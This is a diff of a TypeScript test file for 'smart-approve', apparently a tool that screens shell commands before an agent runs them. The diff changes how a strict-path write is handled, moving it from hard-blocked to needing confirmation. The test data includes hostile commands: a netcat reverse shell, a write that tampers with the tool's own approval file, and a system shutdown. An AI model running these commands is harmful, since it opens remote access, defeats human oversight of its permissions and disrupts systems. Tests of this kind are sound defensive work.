@@ -65,7 +65,6 @@ const disasters: Array<[string, string]> = [
   ["reverse-shell-pivot", "nc host 1234 -e /bin/sh"],
   ["self-privilege-tamper", "echo x > smart-approve.json"],
   ["shutdown-reboot", "shutdown -h now"],
-  ["strict-path-write", "touch /data/sre-bsj/.smoke"],
 ];
 let disastersPassed = 0;
 for (const [expected, command] of disasters) {
@@ -83,7 +82,15 @@ const strictDynamic = analyzeCommand("touch \"$TARGET\"", {
 const strictRead = analyzeCommand("cd /data/sre-bsj && ls", {
   strictPaths: ["/data/sre-bsj"],
 });
-const strictSelfLocks = Number(strictUnknown.hardBlocked || strictDynamic.hardBlocked || strictRead.hardBlocked);
+const strictConfirmed = analyzeCommand("touch /data/sre-bsj/.smoke", {
+  cwd: "/workspace",
+  strictPaths: ["/data/sre-bsj"],
+});
+const strictSelfLocks = Number(
+  strictUnknown.hardBlocked || strictDynamic.hardBlocked || strictRead.hardBlocked ||
+  strictConfirmed.hardBlocked || strictConfirmed.requiresConfirmation !== true ||
+  !strictConfirmed.behaviors.includes("strict-path-write"),
+);
 if (strictUnknown.evidence?.strictPathHint !== true) throw new Error("strict path hint missing");
 
 const config: SmartApproveConfig = {
